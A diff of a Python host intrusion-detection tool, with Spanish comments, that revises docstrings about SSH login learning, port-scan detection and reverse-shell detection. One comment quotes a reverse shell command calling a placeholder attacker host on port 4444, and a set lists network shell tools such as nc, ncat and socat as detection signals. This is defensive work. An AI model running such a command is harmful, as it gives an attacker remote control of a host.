@@ -1984,7 +1984,7 @@ def accepted_logins(since: str = "-30d") -> set[str]:
     Solo del journal, y solo de lo que escribió un binario de sshd (`_EXE`): rsyslog escribe en auth.log lo que le
     llegue, y un `logger -t sshd` de cualquier usuario metería un «Accepted … for root from <su IP>» que la base
     sellaría como conocido, y los accesos reales desde ahí no avisarían (HZ#M4-1 de Q). Sin journald, o si no
-    contesta, no se aprende de ningún fichero (residual de la re-REV de Q): un `ssh -T` o un `scp` saldrá una vez como
+    contesta, no se aprende de ningún fichero: un `ssh -T` o un `scp` saldrá una vez como
     acceso nuevo y se acepta con `arx accept`. Avisar de un acceso falso es ruido; sellarlo, un punto ciego."""
     if not (shutil.which("journalctl") and os.path.exists(JOURNAL_SOCKET)):
         return set()
@@ -2962,8 +2962,7 @@ def detect_port_scan(conns: list[dict] | None = None, now: float | None = None,
     """Una IP que toca muchos puertos locales distintos en poco tiempo = escaneo.
 
     Primario: la pista nft del kernel (`_scan_from_nft`) — ve SYNs aunque el puerto
-    esté cerrado. Fallback (host sin nftables): ventana sobre /proc/net/tcp, que solo
-    ve puertos que ACEPTARON conexión (límite honesto, lab/README).
+    esté cerrado. Fallback (host sin nftables): ventana sobre /proc/net/tcp.
     Nunca señala loopback ni las IPs propias del host.
     """
     now = now if now is not None else time.time()
@@ -3029,9 +3028,8 @@ def detect_port_scan(conns: list[dict] | None = None, now: float | None = None,
 # un peer remoto es la firma del reverse shell (`bash -i >& /dev/tcp/atacante/4444`):
 # un shell de login legítimo habla con sshd por un pty, nunca por un socket TCP propio,
 # así que un bash/sh/nc con conexión de red es casi siempre C2. Los intérpretes de
-# propósito general (python, perl, php) quedan FUERA a propósito: son servidores
-# legítimos habituales y su reverse shell lo cazan los sensores de comportamiento
-# (Falco/eBPF) en F8 — aquí se prefiere no dar falsos positivos (límite honesto).
+# propósito general (python, perl, php) los juzga la detección por comportamiento
+# (W3, 0.1.0): aquí se prefiere no dar falsos positivos.
 SHELL_EXES = {"bash", "sh", "dash", "zsh", "ash", "busybox",
               "nc", "ncat", "netcat", "socat"}
 # W3 (0.1.0): servidores que no lanzan intérpretes conectados a internet. Un proceso con su entrada/salida en un socket
